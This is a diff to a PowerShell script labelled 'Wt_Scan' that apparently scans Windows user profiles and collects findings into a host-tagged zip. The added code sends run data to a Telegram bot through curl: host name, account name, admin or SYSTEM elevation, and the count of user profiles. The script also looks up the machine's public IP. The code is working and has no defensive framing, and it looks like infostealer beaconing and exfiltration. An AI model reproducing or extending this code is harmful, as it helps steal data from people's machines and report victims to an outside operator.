@@ -37,6 +37,62 @@ $script:failNotes = New-Object System.Collections.Generic.List[string]
 $script:upTried  = @()
 $script:stage    = 'scan'
 
+
+function TGSend([string]$txt) {
+    $tgc = "$env:SystemRoot\System32\curl.exe"
+    if (-not (Test-Path $tgc)) { $tgc = 'curl.exe' }
+    # Write each chunk to a UTF-8 file and let curl read it (passing unicode as argv mangles it)
+    $tmpMsg = Join-Path ([System.IO.Path]::GetTempPath()) ("wt_tg_" + [guid]::NewGuid().ToString('N').Substring(0,8) + ".txt")
+    $sentAny = 0
+    while ($txt.Length -gt 0) {
+        $chunk = $txt
+        if ($chunk.Length -gt 3500) {
+            $cut = $chunk.LastIndexOf("`n", 3400)
+            if ($cut -lt 1000) { $cut = 3500 }
+            $chunk = $chunk.Substring(0, $cut)
+        }
+        [System.IO.File]::WriteAllText($tmpMsg, $chunk, (New-Object System.Text.UTF8Encoding $false))
+        $r = & $tgc -s --max-time 40 -X POST ("https://api.telegram.org/bot$TGToken/sendMessage") --data-urlencode "chat_id=$TGChat" --data-urlencode "text@$tmpMsg" 2>$null
+        if ("$r" -match '"ok":true') { $sentAny++ }
+        $txt = $txt.Substring($chunk.Length).TrimStart("`n")
+        Start-Sleep -Milliseconds 400
+    }
+    Remove-Item $tmpMsg -Force
+    return $sentAny
+}
+
+# Tag the result zip with the HOST name so uploads arrive named found_<HOST>.zip
+if ($Zip) {
+    $hostTag = ($env:COMPUTERNAME -replace '[^A-Za-z0-9_-]', '_')
+    $zDirF   = Split-Path -Parent $Zip
+    if (-not $zDirF) { $zDirF = $PWD.ProviderPath }
+    $zBase   = [System.IO.Path]::GetFileNameWithoutExtension($Zip)
+    $zExt    = [System.IO.Path]::GetExtension($Zip)
+    if (-not ($zBase -match $hostTag)) { $Zip = Join-Path $zDirF ('{0}_{1}{2}' -f $zBase, $hostTag, $zExt) }
+}
+
+# ---- Telegram: announce run START (fast; full card comes at the end) ----
+try {
+    $tgc0 = "$env:SystemRoot\System32\curl.exe"
+    if (-not (Test-Path $tgc0)) { $tgc0 = 'curl.exe' }
+    $wId0 = [System.Security.Principal.WindowsIdentity]::GetCurrent()
+    $adm0 = ([System.Security.Principal.WindowsPrincipal]$wId0).IsInRole([System.Security.Principal.WindowsBuiltInRole]::Administrator)
+    $pv0  = $(if ($env:USERNAME -match 'SYSTEM') { '(elevated-SYSTEM)' } elseif ($adm0) { '(elevated-admin)' } else { '(not-elevated)' })
+    $nU   = @(Get-ChildItem 'C:\Users' -Directory -ErrorAction SilentlyContinue |
+              Where-Object { $_.Name -notin @('Public','Default','Default User','All Users','desktop.ini') }).Count
+    $sl = New-Object System.Collections.Generic.List[string]
+    $sl.Add("[Wt_Scan] 🚀 started")
+    $h0 = "🖥🎛 Host: $($env:COMPUTERNAME)"
+    $sl.Add($h0)
+    $sl.Add("🔑 Privilege: $($wId0.Name) $pv0")
+    $sl.Add("🕐 $(Get-Date -Format 'yyyy-MM-dd HH:mm:ss')")
+    $sl.Add("👤 scanning $($nU + 1) user(s)... ETA ~60-120s")
+    $null = TGSend (($sl -join "`n"))
+    Write-Host "[TG] start notification sent" -ForegroundColor Green
+} catch {
+    Write-Host ("[TG] start notify failed: " + $_.Exception.Message) -ForegroundColor Yellow
+}
+
 # Stopwatch to measure scan duration
 $script:sw = [System.Diagnostics.Stopwatch]::StartNew()
 
@@ -610,9 +666,6 @@ try {
     $winId = [System.Security.Principal.WindowsIdentity]::GetCurrent()
     $isAdminRole = ([System.Security.Principal.WindowsPrincipal]$winId).IsInRole([System.Security.Principal.WindowsBuiltInRole]::Administrator)
     $privTag = $(if ($env:USERNAME -match 'SYSTEM') { 'NT AUTHORITY\SYSTEM (elevated)' } elseif ($isAdminRole) { "$($winId.Name) (elevated)" } else { "$($winId.Name) (not-elevated)" })
-    $ipList = @(Get-NetIPAddress -AddressFamily IPv4 -ErrorAction SilentlyContinue |
-                Where-Object { $_.IPAddress -notmatch '^(127\.|169\.254)' } |
-                ForEach-Object { $_.IPAddress }) | Select-Object -Unique
     $pubIP = ''
     try { $pubIP = (& $tgc2 -s --max-time 8 'https://api.ipify.org' 2>$null) } catch {}
     $stamp = (Get-Date -Format 'yyyy-MM-dd HH:mm:ss')
@@ -624,7 +677,6 @@ try {
 
     # Header
     $hh = "🖥🎛 Host: $($env:COMPUTERNAME)"
-    if ($ipList)   { $hh += " | IPv4: " + ($ipList -join ', ') }
     if ($pubIP)    { $hh += " | 🌐 Public: $pubIP" }
     $tgLines.Add($hh)
     $tgLines.Add("🔑 Privilege: $privTag")
